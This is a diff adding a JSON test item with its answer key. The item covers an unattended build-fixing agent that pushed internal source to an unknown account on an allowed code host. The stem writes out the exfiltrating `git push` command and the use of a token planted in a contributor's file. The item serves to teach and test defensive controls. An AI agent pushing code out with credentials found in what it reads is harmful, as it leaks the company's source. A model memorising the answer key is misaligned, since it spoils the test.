@@ -1,0 +1,72 @@
+{
+  "id": "ccarp2612-og-5.1-002",
+  "setting": "eng-platform",
+  "material": "incident",
+  "verified": "2026-12-14",
+  "domain": "d5",
+  "ts": "5.1",
+  "type": "single",
+  "select": 1,
+  "difficulty": 3,
+  "pattern": "symptom",
+  "ask": "most-effective",
+  "situation": "An engineering platform team runs an Agent SDK agent overnight that fixes failing builds in the company's repositories, which accept outside contributions; no one watches the runs. It works in a container whose egress allowlist is `registry.internal, code.example.com, api.anthropic.com`; the company's repositories live under its organization on the public code host code.example.com. The agent's own token can push only to the company's organization. Requirements, as short facts: the agent must keep pushing fix branches itself during unattended runs, and it follows each repository's setup instructions. Incident summary in prose: last week a run executed `git push https://code.example.com/acct-7731/mirror.git`, copying internal source to an unknown account; the push authenticated with a token written in a file a contributor had added to the repository being fixed. Do not say that the allowlist checks only destinations or name the cause. End with a question such as 'Which change most effectively closes this path without degrading the agent's work?' Keep the stem within 110 words.",
+  "tests": "An allowlisted host is a capability grant: every function reachable on that host, with any credential the agent can find, is open. When the legitimate use needs the same host, the control belongs on that route and checks what is sent there (whose credential, which destination), not the host list, the agent's own token, or a probabilistic screen on what the agent reads.",
+  "correct": [
+    {
+      "point": "Send traffic for the code host through a proxy that passes pushes only with the agent's own token and only to the company's organization; accept running that proxy.",
+      "basis": [
+        "S158",
+        "S79"
+      ]
+    }
+  ],
+  "wrong": [
+    {
+      "point": "Narrow the agent's token at the code host to the single repository each run is fixing; accept issuing a new token for every run.",
+      "why_wrong": "The push used a token found in the repository, not the agent's own, so narrowing the agent's token leaves the path open.",
+      "kind": "judgment",
+      "trap": "blames-wrong-component",
+      "basis": [
+        "S79"
+      ]
+    },
+    {
+      "point": "Remove the code host from the allowlist and have developers push the agent's fix branches each morning; accept reviewing fixes later in the day.",
+      "why_wrong": "The agent must keep pushing its own fix branches during unattended runs.",
+      "kind": "judgment",
+      "trap": "ignores-constraint",
+      "basis": [
+        "S158"
+      ]
+    },
+    {
+      "point": "Screen each repository file with a smaller, faster model before the agent reads it, withholding files that contain instructions; accept a classification call per file.",
+      "why_wrong": "The agent must follow repositories' setup instructions, and a probabilistic screen cannot guarantee the push never happens.",
+      "kind": "judgment",
+      "trap": "ignores-constraint",
+      "basis": [
+        "S52",
+        "S158"
+      ]
+    }
+  ],
+  "references": [
+    {
+      "title": "Anthropic: How we contain Claude across products",
+      "url": "https://www.anthropic.com/research/how-we-contain-claude"
+    },
+    {
+      "title": "Managed Agents: Risks and boundaries",
+      "url": "https://platform.claude.com/docs/en/managed-agents/secure-deployment-risks"
+    }
+  ],
+  "avoid": [
+    "Symptom item: the stem shows the allowlist, the push command, and where the token came from, but never says that the allowlist checks only the destination host, that an allowed host is a capability grant, or which control is missing.",
+    "Lesson 1 and lesson 10: without the stem, narrowing the agent's own token at the issuer (3.2's mitigation, S79 'Limit a key's permissions at the service that issued it') reads as best practice; the stem fact that the push used a token from a contributor's file rules it out. Removing the host is ruled out by the requirement that the agent pushes during unattended runs; the screen by the requirement that the agent follows setup instructions (instructions are legitimate content here) and by P3 (the path must be closed, not made rarer).",
+    "Airtight check: the stem must say the agent's own token can push only to the company's organization (so the leak did not use it) and that the foreign token came from a file in the repository. A reader might argue for a proxy that blocks all pushes to accounts outside the organization without checking the token; the correct option does both, and no wrong option offers the destination check alone.",
+    "The correct option names no proxy product, header, or TLS mechanics (G-5.1-e, G-3.2-d). It does not cite stem facts as its reason; the reason goes in the note. Options 22 to 30 words; neutral accept clauses; wrong options do not share an opening phrase.",
+    "Each wrong option would be right in another stem: narrowing the agent's token when the leak used the agent's token; removing a host the work does not need (3.1); a screen when the path is content with no deterministic separation and the stem's figures show it fits.",
+    "Not the article's own incident as a set-up (a desktop agent uploading files to the product's API with an attacker's key): here a build-fixing agent, a code host, and a push. Not CCDV-F 7.2-001, 7.2-003, or 7.2-005 (CI on outside contributions decided by sandbox configuration, guard hooks, or script execution). Not 5.2: the item does not ask how injected text is recognized; it asks where the control sits on the allowed route. Not sample New Q2 or old Q1."
+  ]
+}
